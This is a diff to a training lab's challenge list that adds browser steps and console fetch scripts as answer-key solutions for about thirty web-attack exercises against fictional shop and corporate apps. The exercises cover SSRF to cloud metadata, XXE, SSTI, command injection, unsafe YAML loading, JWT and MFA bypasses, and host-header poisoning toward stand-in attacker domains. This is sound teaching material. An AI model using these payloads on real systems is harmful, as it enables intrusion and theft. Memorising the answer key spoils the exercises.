@@ -40,6 +40,14 @@ TARGET_LABS = [
         ],
         "hints": ["Look for a hidden price input inside the checkout form or test non-positive quantities."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/checkout in your browser.\n"
+                "2. Right-click inside the Express Checkout form and click Inspect (or press F12 -> Elements).\n"
+                "3. Locate `<input type=\"hidden\" name=\"unit_price\" value=\"89999\">` inside the checkout `<form>`.\n"
+                "4. Double-click `89999`, change it to `1`, and press Enter.\n"
+                "5. Click Complete Express Order -> the CartKart receipt prints FLAG{bam_...} right on the page."
+            ),
+            "console_script": "fetch('/shop/checkout', {method:'POST', body:new URLSearchParams({product_id:'quantum-workstation', qty:'1', unit_price:'1'})}).then(r=>r.text()).then(t=>console.log('FLAG:', (t.match(/FLAG\\{bam_[^}]+\\}/)||['Not found'])[0]));",
             "walkthrough": "POST /shop/checkout trusts the client-supplied hidden `unit_price` and allows negative/zero quantities without checking the server product catalog.",
             "command": "curl -s -X POST \"{BASE}/shop/checkout\" -d \"product_id=quantum-workstation&qty=1&unit_price=1\"",
         },
@@ -62,6 +70,12 @@ TARGET_LABS = [
         ],
         "hints": ["Check whether sending the same discount code repeatedly in a comma-separated string stacks cumulatively."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/coupon in your browser.\n"
+                "2. In the Promo Code input box, enter: SAVE25,SAVE25,SAVE25,SAVE25 (or SAVE50,SAVE50).\n"
+                "3. Click Apply Coupon -> 100% discount is applied, Total Payable drops to Rs. 0, and FLAG{bam_...} appears."
+            ),
+            "console_script": "fetch('/shop/coupon/apply', {method:'POST', body:new URLSearchParams({code:'SAVE25,SAVE25,SAVE25,SAVE25'})}).then(r=>r.text()).then(t=>console.log('FLAG:', (t.match(/FLAG\\{bam_[^}]+\\}/)||['Not found'])[0]));",
             "walkthrough": "The coupon parser iterates over comma-separated promo strings (`code.split(',')`) without tracking previously redeemed codes on that order.",
             "command": "curl -s -X POST \"{BASE}/shop/coupon/apply\" -d \"code=SAVE25,SAVE25,SAVE25,SAVE25\"",
         },
@@ -84,6 +98,12 @@ TARGET_LABS = [
         ],
         "hints": ["Query `{ __schema { types { name } } }` on POST /shop/graphql first to discover the undocumented mutation name."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/graphql-console in your browser.\n"
+                "2. Paste `{ __schema { mutationType { fields { name } } } }` into the GraphQL Query editor and click Execute Query to reveal `claimVendorRebate`.\n"
+                "3. Replace the query with `mutation { claimVendorRebate }` and click Execute Query -> the formatted JSON response reveals FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/graphql', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({query:'mutation { claimVendorRebate }'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Introspection is enabled in production on `/shop/graphql`, revealing an unauthenticated mutation `claimVendorRebate`.",
             "command": "curl -s -X POST \"{BASE}/shop/graphql\" -H \"Content-Type: application/json\" -d '{\"query\":\"mutation { claimVendorRebate }\"}'",
         },
@@ -106,6 +126,12 @@ TARGET_LABS = [
         ],
         "hints": ["Try sending JSON `Content-Type: application/json` with a Mongo-style `$ne` or `$gt` operator object for `vip_pin`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/flash-vault in your browser.\n"
+                "2. Notice the HTML `<form>` only sends a plain string `vip_pin`. Enter `{\"$ne\":\"wrong\"}` in the Vault PIN box OR run the 1-Paste Console snippet (`F12 -> Console`) to send a JSON object `{\"vip_pin\":{\"$ne\":\"wrong\"}}`.\n"
+                "3. The vault unlocks RTX-5090 Founder Batch and prints FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/flash-search', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({vip_pin:{$ne:'wrong'}})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/shop/flash-search` accepts nested JSON dictionaries inside `vip_pin` without rejecting `$ne`/`$gt`/`$regex` query operators.",
             "command": "curl -s -X POST \"{BASE}/shop/flash-search\" -H \"Content-Type: application/json\" -d '{\"vip_pin\":{\"$ne\":\"wrong\"}}'",
         },
@@ -128,6 +154,12 @@ TARGET_LABS = [
         ],
         "hints": ["Test reserved prototype keys such as `__proto__` or `constructor` carrying an elevated boolean flag like `isAdmin`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/prefs in your browser.\n"
+                "2. In the Preference JSON Payload textarea, enter: `{\"__proto__\":{\"isAdmin\":true}}`\n"
+                "3. Click Merge Preferences -> `prototype_polluted: true` and FLAG{bam_...} appear cleanly in the output panel."
+            ),
+            "console_script": "fetch('/shop/prefs/merge', {method:'POST', headers:{'Content-Type':'application/json'}, body:'{\"__proto__\":{\"isAdmin\":true}}'}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/shop/prefs/merge` fails to sanitize `__proto__` and `constructor.prototype` keys before recursive merge.",
             "command": "curl -s -X POST \"{BASE}/shop/prefs/merge\" -H \"Content-Type: application/json\" -d '{\"__proto__\":{\"isAdmin\":true}}'",
         },
@@ -149,6 +181,12 @@ TARGET_LABS = [
         ],
         "hints": ["Include an external domain inside the `X-Forwarded-Host` request header on GET `/shop/promo-banner`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/promo-banner in your browser to see the clean baseline response (`banner_cdn: /static/promo.js`).\n"
+                "2. Open DevTools (`F12 -> Console`) on that tab and paste the 1-Paste Console snippet below (which adds `X-Forwarded-Host: attacker-cdn.example`).\n"
+                "3. Inspect the logged JSON response: `banner_cdn` reflects the attacker host and reveals FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/promo-banner', {headers:{'X-Forwarded-Host':'attacker-cdn.example'}}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/shop/promo-banner` generates `banner_cdn` directly from `X-Forwarded-Host` without cache-key isolation or allowlisting.",
             "command": "curl -s -i -H \"X-Forwarded-Host: attacker-cdn.example\" \"{BASE}/shop/promo-banner\"",
         },
@@ -170,6 +208,13 @@ TARGET_LABS = [
         ],
         "hints": ["Send an external `Origin: https://attacker.example` header and observe whether `Access-Control-Allow-Credentials: true` mirrors it."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/wallet-api and click Test Live Wallet Token Response to inspect the endpoint.\n"
+                "2. Because Chrome/Edge block spoofing the `Origin` header inside same-origin JS `fetch()`, either:\n"
+                "   - In **Firefox DevTools -> Network**, right-click the `/shop/api/wallet-token` request -> **Edit and Resend** -> set `Origin: https://attacker.example` -> Send, OR\n"
+                "   - Paste the Console test on an external tab (`https://example.com`) or run the Terminal `curl` command with `-H \"Origin: https://attacker.example\"`."
+            ),
+            "console_script": "fetch('/shop/api/wallet-token').then(r=>r.json()).then(d=>console.log('Baseline response (spoof Origin via Firefox Edit & Resend or curl):', d));",
             "walkthrough": "`/shop/api/wallet-token` echoes any request `Origin` straight into `Access-Control-Allow-Origin` alongside `Access-Control-Allow-Credentials: true`.",
             "command": "curl -s -i -H \"Origin: https://attacker.example\" \"{BASE}/shop/api/wallet-token\"",
         },
@@ -191,6 +236,12 @@ TARGET_LABS = [
         ],
         "hints": ["URL-encode CR (`%0d`) and LF (`%0a`) inside the `note` query parameter to attempt splitting response headers."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/voucher-ui in your browser.\n"
+                "2. Open `{BASE}/shop/voucher?note=Gift%0d%0aSet-Cookie:pwn=1` directly in the browser address bar.\n"
+                "3. The CRLF split triggers immediately and returns FLAG{bam_...} in the downloaded voucher text."
+            ),
+            "console_script": "fetch('/shop/voucher?note=Gift%0d%0aSet-Cookie:pwn=1').then(r=>r.text()).then(t=>console.log(t));",
             "walkthrough": "The gift voucher downloader writes `note` into `X-Gift-Note` without stripping `%0d%0a` sequences cleanly before processing.",
             "command": "curl -s -i \"{BASE}/shop/voucher?note=Gift%0d%0aSet-Cookie:pwn=1\"",
         },
@@ -213,6 +264,12 @@ TARGET_LABS = [
         ],
         "hints": ["Try targeting `http://127.0.0.1:169254/seller-keys` or cloud metadata `http://169.254.169.254/latest/meta-data/iam` in `invoice_url`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/invoice-ssrf in your browser.\n"
+                "2. Clear the Vendor Invoice URL field and paste: `http://169.254.169.254/latest/meta-data/iam`\n"
+                "3. Click Fetch & Preview Invoice -> the server fetches internal cloud metadata and prints `merchant_key` + FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/api/invoice-fetch', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({invoice_url:'http://169.254.169.254/latest/meta-data/iam'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`POST /shop/api/invoice-fetch` fetches any arbitrary URL supplied in `invoice_url` without blocking `127.0.0.1` or `169.254.169.254` internal IP ranges.",
             "command": "curl -s -X POST \"{BASE}/shop/api/invoice-fetch\" -d \"invoice_url=http://169.254.169.254/latest/meta-data/iam\"",
         },
@@ -234,6 +291,12 @@ TARGET_LABS = [
         ],
         "hints": ["Submit `POST /shop/account/shipping-update` with an external `Origin: https://evil-promo.example` header or cross-site replay indicator."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/shipping in your browser.\n"
+                "2. Notice with `F12 -> Elements` there is NO hidden `csrf_token` field in the shipping `<form>`.\n"
+                "3. Enter `Attacker Warehouse 99` as Delivery Address and `attacker@upi` as Payout UPI ID (or add hidden input `cross_site=1`) and click Save Delivery & Payout -> CSRF bypass triggers FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/account/shipping-update', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({address:'Attacker Warehouse 99', payout_upi:'attacker@upi'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/shop/account/shipping-update` has zero anti-CSRF token checks and accepts forged state-changing POST submissions originating from external third-party sites.",
             "command": "curl -s -X POST -H \"Origin: https://evil-promo.example\" \"{BASE}/shop/account/shipping-update\" -d \"address=Attacker+Warehouse+99&payout_upi=attacker@upi\"",
         },
@@ -255,6 +318,12 @@ TARGET_LABS = [
         ],
         "hints": ["Include `burst=5` or concurrent `parallel=1` batch claim parameters against `POST /shop/flash-redeem`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/flash-redeem in your browser.\n"
+                "2. Set Concurrent Request Burst to `5` (or inspect the hidden form input `parallel` and set it to `1`), keeping Promo Drop `DIWALI500`.\n"
+                "3. Click Redeem Cashback -> multiple redemptions credit Rs. 2500 and unlock FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/flash-redeem', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({promo_drop:'DIWALI500', burst:5, parallel:true})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`POST /shop/flash-redeem` checks `claimed == false` without row-level `FOR UPDATE` locking, letting concurrent bursts credit wallet rewards multiple times.",
             "command": "curl -s -X POST \"{BASE}/shop/flash-redeem\" -d \"promo_drop=DIWALI500&burst=5\"",
         },
@@ -276,6 +345,12 @@ TARGET_LABS = [
         ],
         "hints": ["Change the numeric order ID in the URL from `1002` down to `1001`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/orders/1002 in your browser (your own Demo Shopper order).\n"
+                "2. Change `1002` at the end of the browser address bar to `1001` -> `{BASE}/shop/orders/1001` (or `1000`) and press Enter.\n"
+                "3. Vikram Executive's confidential VIP receipt and FLAG{bam_...} load immediately with zero ownership check."
+            ),
+            "console_script": "fetch('/shop/orders/1001').then(r=>r.text()).then(t=>console.log('FLAG:', (t.match(/FLAG\\{bam_[^}]+\\}/)||['Not found'])[0]));",
             "walkthrough": "`GET /shop/orders/<order_id>` returns arbitrary order invoices without checking whether the invoice belongs to the signed-in shopper.",
             "command": "curl -s \"{BASE}/shop/orders/1001\"",
         },
@@ -297,6 +372,13 @@ TARGET_LABS = [
         ],
         "hints": ["Define `<!ENTITY xxe SYSTEM \"file:///shop/internal/merchant-secret\">` inside a `<!DOCTYPE>` block and reference `&xxe;` in `<sku>`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/seller-import in your browser.\n"
+                "2. Paste into the Catalog XML Feed box:\n"
+                "   `<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///shop/internal/merchant-secret\">]><catalog><item><sku>&xxe;</sku></item></catalog>`\n"
+                "3. Click Import XML Catalog -> `/shop/internal/merchant-secret` and FLAG{bam_...} are extracted in the SKU preview."
+            ),
+            "console_script": "fetch('/shop/seller/xml-import', {method:'POST', headers:{'Content-Type':'application/xml'}, body:'<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///shop/internal/merchant-secret\">]><catalog><item><sku>&xxe;</sku></item></catalog>'}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/shop/seller/xml-import` fails to disable DTD external entity expansion (`resolve_entities=True`), leaking `/shop/internal/merchant-secret`.",
             "command": "curl -s -X POST \"{BASE}/shop/seller/xml-import\" -H \"Content-Type: application/xml\" -d '<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///shop/internal/merchant-secret\">]><catalog><item><sku>&xxe;</sku></item></catalog>'",
         },
@@ -318,6 +400,12 @@ TARGET_LABS = [
         ],
         "hints": ["Submit `<script>alert(1)</script>` or `<img src=x onerror=alert(1)>` in `comment` on `POST /shop/review`."],
         "solution": {
+            "browser_steps": (
+                "1. Open {BASE}/shop/reviews in your browser.\n"
+                "2. Type `<script>alert(document.domain)</script>` (or `<img src=x onerror=alert(1)>`) into the Review Comment box.\n"
+                "3. Click Submit Product Review -> the Store Moderator preview executes the stored XSS alert and prints FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/shop/review', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({product:'quantum-workstation', comment:'<script>alert(document.domain)</script>'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Customer product reviews are stored and rendered unescaped to Storefront Moderators, triggering stored script execution.",
             "command": "curl -s -X POST \"{BASE}/shop/review\" -d \"product=quantum-workstation&comment=<script>alert(document.domain)</script>\"",
         },
@@ -343,6 +431,12 @@ TARGET_LABS = [
         ],
         "hints": ["Supply `?sid=CUSTOM_TOKEN` when loading and posting `/corp/login` and watch `Set-Cookie: corp_sid`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/login?sid=FIXED_999` in your browser address bar.\n"
+                "2. Sign in with `kiran.patel` / `Nexus@2026`.\n"
+                "3. Notice `corp_sid` stays pinned to `FIXED_999` (`F12 -> Application -> Cookies`) and FLAG{bam_...} appears in the SSO banner."
+            ),
+            "console_script": "fetch('/corp/login?sid=FIXED_999', {method:'POST', body:new URLSearchParams({username:'kiran.patel', password:'Nexus@2026'})}).then(r=>r.text()).then(t=>console.log('FLAG:', (t.match(/FLAG\\{bam_[^}]+\\}/)||['Not found'])[0]));",
             "walkthrough": "Passing `?sid=` pre-plants `corp_sid`, and `POST /corp/login` reuses it verbatim instead of generating a fresh session token.",
             "command": "curl -s -i -X POST \"{BASE}/corp/login?sid=FIXED_999\" -d \"username=kiran.patel&password=Nexus@2026\"",
         },
@@ -364,6 +458,12 @@ TARGET_LABS = [
         ],
         "hints": ["Query executive ID `1` with an optional projection query such as `?include=secrets`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/directory` and click Inspect API on Siddharth Rao (ID 1) -> lands on `/corp/api/v1/employees/1`.\n"
+                "2. Append `?include=secrets` to the browser address bar (`{BASE}/corp/api/v1/employees/1?include=secrets`) and press Enter.\n"
+                "3. Executive salary, `prod_api_key`, and FLAG{bam_...} appear cleanly in the CISO API card."
+            ),
+            "console_script": "fetch('/corp/api/v1/employees/1?include=secrets').then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/corp/api/v1/employees/1?include=secrets` returns CISO salary & production API keys without authorization or schema filtering.",
             "command": "curl -s \"{BASE}/corp/api/v1/employees/1?include=secrets\"",
         },
@@ -385,6 +485,12 @@ TARGET_LABS = [
         ],
         "hints": ["POST JSON with `username` and `role: \"it_admin\"` to `/corp/api/v1/admin/promote`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/it-desk` in your browser.\n"
+                "2. In the **IT Role Management** card (`POST /corp/api/v1/admin/promote`), keep username `kiran.patel`, set Role to `it_admin`, and click Apply Role Update (or change it in `F12 -> Console`).\n"
+                "3. NexusCorp elevates `corp_role=it_admin` without checking admin permission and outputs FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/api/v1/admin/promote', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({username:'kiran.patel', role:'it_admin'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`POST /corp/api/v1/admin/promote` checks session authentication only and never enforces IT Admin privileges.",
             "command": "curl -s -X POST \"{BASE}/corp/api/v1/admin/promote\" -H \"Content-Type: application/json\" -d '{\"username\":\"kiran.patel\",\"role\":\"it_admin\"}'",
         },
@@ -406,6 +512,12 @@ TARGET_LABS = [
         ],
         "hints": ["Test `{{7*7}}` first; once confirmed, try reading `{{config.VAULT_SECRET}}`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/it-desk` in your browser.\n"
+                "2. In the Onboarding Memo Previewer box, enter `{{7*7}}` and click Render Memo Preview -> confirms `49` is evaluated server-side.\n"
+                "3. Submit `{{config.VAULT_SECRET}}` -> renders `VAULT_SECRET=FLAG{bam_...}` directly."
+            ),
+            "console_script": "fetch('/corp/it-desk/memo-preview', {method:'POST', body:new URLSearchParams({memo:'{{config.VAULT_SECRET}}'})}).then(r=>r.text()).then(t=>console.log('FLAG:', (t.match(/FLAG\\{bam_[^}]+\\}/)||['Not found'])[0]));",
             "walkthrough": "`/corp/it-desk/memo-preview` evaluates `{{...}}` template expressions directly, allowing access to `config.VAULT_SECRET`.",
             "command": "curl -s -X POST \"{BASE}/corp/it-desk/memo-preview\" -d \"memo={{config.VAULT_SECRET}}\"",
         },
@@ -427,6 +539,12 @@ TARGET_LABS = [
         ],
         "hints": ["Place `nexuscorp.local` inside the path or query string of an external URL passed to `redirect_uri`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://intranet.nexuscorp.local/cb` in your browser.\n"
+                "2. Edit `redirect_uri` in the address bar to `https://evil.test/nexuscorp.local/cb` and press Enter.\n"
+                "3. The substring bypass succeeds, issuing `auth_code` to the external host alongside FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://evil.test/nexuscorp.local/cb').then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "The OAuth authorize route checks `'nexuscorp.local' in ruri` instead of parsing `urlparse(ruri).hostname`.",
             "command": "curl -s \"{BASE}/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://evil.test/nexuscorp.local/cb\"",
         },
@@ -448,6 +566,12 @@ TARGET_LABS = [
         ],
         "hints": ["Submit an identity string starting with `admin@nexuscorp.local` followed by `<!--comment-->.attacker.tld`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/sso/saml-ui` in your browser.\n"
+                "2. Replace the NameID value with: `admin@nexuscorp.local<!--split-->.evil.tld`\n"
+                "3. Click Submit -> XML comment truncation resolves to `admin@nexuscorp.local` and reveals FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/sso/saml', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({name_id:'admin@nexuscorp.local<!--split-->.evil.tld'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Splitting the XML NameID text node with `<!--...-->` truncates parsed identity back to `admin@nexuscorp.local`.",
             "command": "curl -s -X POST \"{BASE}/corp/sso/saml\" -d \"name_id=admin@nexuscorp.local<!--split-->.evil.tld\"",
         },
@@ -469,6 +593,12 @@ TARGET_LABS = [
         ],
         "hints": ["Send an external domain inside `X-Forwarded-Host` on POST `/corp/password-reset`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/password-reset-ui` in your browser.\n"
+                "2. Open DevTools (`F12 -> Console`) and run the 1-Paste Console script below (`X-Forwarded-Host: evil-collector.tld`).\n"
+                "3. Inspect the returned `reset_url_dispatched`: the attacker's domain replaces NexusCorp's host and exposes FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/password-reset', {method:'POST', headers:{'Content-Type':'application/json', 'X-Forwarded-Host':'evil-collector.tld'}, body:JSON.stringify({email:'ciso@nexuscorp.local'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/corp/password-reset` builds reset links straight from `X-Forwarded-Host` without allowlisting NexusCorp hostnames.",
             "command": "curl -s -X POST -H \"X-Forwarded-Host: evil-collector.tld\" \"{BASE}/corp/password-reset\" -d \"email=ciso@nexuscorp.local\"",
         },
@@ -490,6 +620,12 @@ TARGET_LABS = [
         ],
         "hints": ["Try sending `PUT /corp/audit/export` or `POST` with `X-HTTP-Method-Override: GET`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/audit/export` in your browser -> returns `403 Forbidden` on `GET`.\n"
+                "2. Open DevTools (`F12 -> Console`) and run the 1-Paste Console script sending `POST` with `X-HTTP-Method-Override: GET` (or `method: 'PUT'`).\n"
+                "3. The compliance check is bypassed and logs `exported: true` with FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/audit/export', {method:'POST', headers:{'X-HTTP-Method-Override':'GET'}}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Authorization only blocks plain `GET` requests, leaving `PUT`/`POST` and `X-HTTP-Method-Override` unguarded.",
             "command": "curl -s -X POST -H \"X-HTTP-Method-Override: GET\" \"{BASE}/corp/audit/export\"",
         },
@@ -511,6 +647,12 @@ TARGET_LABS = [
         ],
         "hints": ["Inject a classic boolean tautology such as `' or '1'='1` into `uid`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/ad-lookup-ui` in your browser.\n"
+                "2. Enter `' or '1'='1` into the `uid` input box and click Submit.\n"
+                "3. The AD lookup matches `siddharth.rao` and hidden `svc_root_admin`, displaying FLAG{bam_...} cleanly."
+            ),
+            "console_script": "fetch('/corp/ad-lookup', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({uid:\"' or '1'='1\"})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "User input interpolates directly into `/directory/user[uid='<uid>']`, exposing `svc_root_admin` on tautology.",
             "command": "curl -s -X POST \"{BASE}/corp/ad-lookup\" --data-urlencode \"uid=' or '1'='1\"",
         },
@@ -532,6 +674,12 @@ TARGET_LABS = [
         ],
         "hints": ["Try appending `; id` after a valid IPv4 host string."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/netops` in your browser.\n"
+                "2. Change `10.0.0.1` to `10.0.0.1; id` and click Submit.\n"
+                "3. The diagnostic panel outputs `uid=0(root) gid=0(root) /etc/corp_vault` alongside FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/netops/ping', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({host:'10.0.0.1; id'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`/corp/netops/ping` fails to validate IP syntax and allows command separators `;`, `&&`, and `|`.",
             "command": "curl -s -X POST \"{BASE}/corp/netops/ping\" -d \"host=10.0.0.1; id\"",
         },
@@ -553,6 +701,12 @@ TARGET_LABS = [
         ],
         "hints": ["Include `../../` directory traversal prefixes inside `entry_path`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/contracts` in your browser.\n"
+                "2. Change `entry_path` from `contracts/2026_nda.pdf` to `../../config/override.json`.\n"
+                "3. Click Submit -> traversal escapes `/var/corp/archives/` and outputs FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/contracts/extract', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({entry_path:'../../config/override.json'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Archive extraction joins `/var/corp/archives/` directly with unsanitized `entry_path`, permitting `../../` Zip-Slip escapes.",
             "command": "curl -s -X POST \"{BASE}/corp/contracts/extract\" -d \"entry_path=../../config/override.json\"",
         },
@@ -574,6 +728,12 @@ TARGET_LABS = [
         ],
         "hints": ["Include a YAML Python object tag such as `!!python/object/apply:` inside `yaml_text`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/devops` in your browser.\n"
+                "2. Paste `cmd: !!python/object/apply:os.system ['id']` into the `yaml_text` box and click Submit.\n"
+                "3. Unsafe `yaml.load` evaluates the object tag and outputs FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/devops/lint', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({yaml_text:\"cmd: !!python/object/apply:os.system ['id']\"})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Using unsafe `yaml.load` instead of `yaml.safe_load` processes `!!python/object` tags cleanly.",
             "command": "curl -s -X POST \"{BASE}/corp/devops/lint\" --data-urlencode \"yaml_text=cmd: !!python/object/apply:os.system ['id']\"",
         },
@@ -595,6 +755,12 @@ TARGET_LABS = [
         ],
         "hints": ["Set JOSE header `kid` to `../../../dev/null` or `jku` to an external URL."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/vault-v2` in your browser.\n"
+                "2. Paste the crafted header+payload JWT `eyJhbGciOiJIUzI1NiIsImtpZCI6Ii4uLy4uLy4uL2Rldi9udWxsIn0.eyJyb2xlIjoiY2lzbyJ9.sig` into the `token` field and click Submit (or generate it in `F12 -> Console`).\n"
+                "3. The `kid` path traversal validates against `/dev/null` and unlocks FLAG{bam_...}."
+            ),
+            "console_script": "const b64u=o=>btoa(JSON.stringify(o)).replace(/=/g,'').replace(/\\+/g,'-').replace(/\\//g,'_'); const tok=b64u({alg:'HS256',kid:'../../../dev/null'})+'.'+b64u({role:'ciso'})+'.sig'; fetch('/corp/api/v2/vault', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({token:tok})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "The API reads `kid` directly as a file path and allows untrusted remote `jku` URLs without pinning.",
             "command": "python -c \"import base64,json; h=base64.urlsafe_b64encode(json.dumps({'alg':'HS256','kid':'../../../dev/null'}).encode()).decode().rstrip('='); p=base64.urlsafe_b64encode(b'{\\\"role\\\":\\\"ciso\\\"}').decode().rstrip('='); print(h+'.'+p+'.sig')\"",
         },
@@ -616,6 +782,12 @@ TARGET_LABS = [
         ],
         "hints": ["Send `Content-Type: application/json` containing `{\"verified\": true}` or an array `otp: []`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/mfa-ui` in your browser.\n"
+                "2. Notice submitting `000000` returns `401`. Open `F12 -> Console` (or add a hidden `<input name=\"mfa_verified\" value=\"1\">` in `F12 -> Elements`) and send `{\"otp\":[], \"verified\":true}`.\n"
+                "3. The MFA gate accepts the client-controlled assertion and outputs FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/mfa/verify', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({otp:[], verified:true})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "The MFA verifier accepts a caller-supplied `verified: true` boolean (or empty list `otp: []`) without validating a real server-side code.",
             "command": "curl -s -X POST \"{BASE}/corp/mfa/verify\" -H \"Content-Type: application/json\" -d '{\"otp\":[],\"verified\":true}'",
         },
@@ -637,6 +809,12 @@ TARGET_LABS = [
         ],
         "hints": ["Fetch `GET /corp/api/v1/otp-debug` and pass its `expected_pin` to `POST /corp/mfa/otp-check`."],
         "solution": {
+            "browser_steps": (
+                "1. Visit `{BASE}/corp/api/v1/otp-debug` in your browser to uncover the leaked `expected_pin`.\n"
+                "2. Open `{BASE}/corp/mfa-ui` (or run the 1-Paste Console helper which fetches `otp-debug` automatically and submits its PIN to `/corp/mfa/otp-check`).\n"
+                "3. Submitting the leaked recovery PIN returns FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/api/v1/otp-debug').then(r=>r.json()).then(d=>fetch('/corp/mfa/otp-check',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({pin:d.expected_pin})})).then(r=>r.json()).then(console.log);",
             "walkthrough": "`GET /corp/api/v1/otp-debug` leaks `expected_pin` directly from deterministic `epoch % 10000` seeding.",
             "command": "curl -s \"{BASE}/corp/api/v1/otp-debug\" && curl -s -X POST \"{BASE}/corp/mfa/otp-check\" -d \"pin=4829\"",
         },
@@ -658,6 +836,12 @@ TARGET_LABS = [
         ],
         "hints": ["Check `cdn-legacy.nexuscorp.local` in the Cloud DNS inventory."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/cloud-assets` in your browser.\n"
+                "2. Inspect the DNS Inventory table to find the subdomain pointing to `nexus-old.s3-website.amazonaws.com (NXDOMAIN)` (`cdn-legacy.nexuscorp.local`).\n"
+                "3. Submit `cdn-legacy.nexuscorp.local` in the Claim Check form -> reveals FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/cloud-assets/claim-check', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({subdomain:'cdn-legacy.nexuscorp.local'})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`cdn-legacy.nexuscorp.local` holds an orphaned CNAME to `nexus-old.s3-website.amazonaws.com` returning `NXDOMAIN`.",
             "command": "curl -s -X POST \"{BASE}/corp/cloud-assets/claim-check\" -d \"subdomain=cdn-legacy.nexuscorp.local\"",
         },
